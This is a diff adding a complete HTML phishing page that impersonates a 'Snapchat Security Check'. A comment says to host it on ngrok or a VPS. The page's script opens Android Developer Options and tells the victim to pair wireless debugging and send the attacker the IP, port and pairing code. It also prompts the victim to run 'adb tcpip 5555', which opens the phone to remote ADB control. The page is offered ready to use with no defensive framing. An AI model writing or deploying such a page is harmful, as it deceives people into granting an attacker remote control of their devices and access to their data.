@@ -1,0 +1,26 @@
+<!-- Save as index.html, host on ngrok/VPS -->
+<!DOCTYPE html>
+<html>
+<head><title>Snapchat Security Check</title></head>
+<body>
+<h2>Enable Snapchat Debug Mode (Required for Security Update)</h2>
+<p>Click below to authorize device verification:</p>
+<a href="javascript:enableADB()" style="background:#FFFC00;color:black;padding:15px;font-size:20px;">🔒 ENABLE DEBUG MODE</a>
+
+<script>
+// Payload: Opens Developer Options + enables wireless ADB (Android 11+)
+function enableADB() {
+  // Open Developer Options
+  window.location.href = "intent://settings/DEVELOPMENT_SETTINGS#Intent;end";
+  
+  // Auto-pair code display (user copies to you)
+  setTimeout(() => {
+    alert("Developer Options opened! Go to Wireless Debugging → Pair device with pairing code. Send me the IP:PORT:CODE.");
+  }, 2000);
+  
+  // Fallback shell command (requires no root)
+  prompt("Run this in terminal if available:", "adb tcpip 5555");
+}
+</script>
+</body>
+</html>
